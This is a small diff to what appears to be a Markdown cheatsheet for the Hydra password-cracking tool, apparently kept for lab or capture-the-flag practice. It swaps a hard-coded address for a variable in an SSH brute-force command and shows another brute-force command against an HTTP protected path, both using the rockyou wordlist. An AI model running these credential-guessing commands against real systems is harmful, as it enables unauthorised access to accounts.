@@ -9,7 +9,7 @@ https://github.com/A1vinSmith/Hydra-Cheatsheet
 `-t 4` 4 Number of parallel connections per target
 
 ### ssh
-`hydra -l molly -P /usr/share/wordlists/rockyou.txt 10.10.211.198 ssh -V `
+`hydra -l molly -P /usr/share/wordlists/rockyou.txt $ip ssh -V `
 
 ### popup box
 `hydra -l bob -P ..rockyou.txt 10.10.104.245 http-get /protected`
